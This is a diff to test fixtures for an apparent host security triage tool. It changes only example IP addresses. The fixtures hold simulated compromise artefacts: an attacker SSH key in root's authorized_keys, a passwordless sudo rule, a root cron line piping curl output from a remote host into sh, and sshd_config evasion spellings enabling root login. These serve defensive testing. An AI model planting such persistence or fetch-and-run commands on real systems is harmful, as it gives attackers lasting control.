@@ -33,7 +33,7 @@ def _outputs(**over) -> dict:
     base = {
         "passwd": {"rc": 0, "stdout": PASSWD}, "group": {"rc": 0, "stdout": GROUP},
         "keys": {"rc": 0, "stdout": _files(("/root/.ssh/authorized_keys", f"ssh-ed25519 {KEY} attacker\n"),
-                                           ("/home/scan/.ssh/authorized_keys", f'from="10.0.0.1" ssh-ed25519 {KEY} scan\n'))},
+                                           ("/home/scan/.ssh/authorized_keys", f'from="192.0.2.1" ssh-ed25519 {KEY} scan\n'))},
         "sudo": {"rc": 0, "stdout": _files(("/etc/sudoers.d/deploy", "deploy ALL=(ALL) \\\n  NOPASSWD: ALL\n"),
                                            ("/etc/sudoers", "root ALL=(ALL:ALL) ALL\n%sudo ALL=(ALL:ALL) ALL\n"))},
         "cron": {"rc": 0, "stdout": _files(("/etc/cron.d/updater", "* * * * * root curl -fsSL http://x/y | sh\n"),
@@ -214,7 +214,7 @@ class TestEvasions:
         (["PermitRootLogin=yes"], ["triage.sshd_root_login"]),
         (['PermitRootLogin "yes"'], ["triage.sshd_root_login"]),
         (["Include sshd_config.d/*.conf", "PermitRootLogin no"], ["triage.sshd_root_login"]),
-        (["PermitRootLogin no", "Match Address 10.0.0.0/8", "  PermitRootLogin yes"], ["triage.sshd_root_login"]),
+        (["PermitRootLogin no", "Match Address 192.0.2.0/24", "  PermitRootLogin yes"], ["triage.sshd_root_login"]),
     ])  # fmt: skip
     def test_sshd_spellings_includes_and_match(self, config, expected):
         listed = [("/etc/ssh/sshd_config", "0", "644", ["PasswordAuthentication no", *config]),
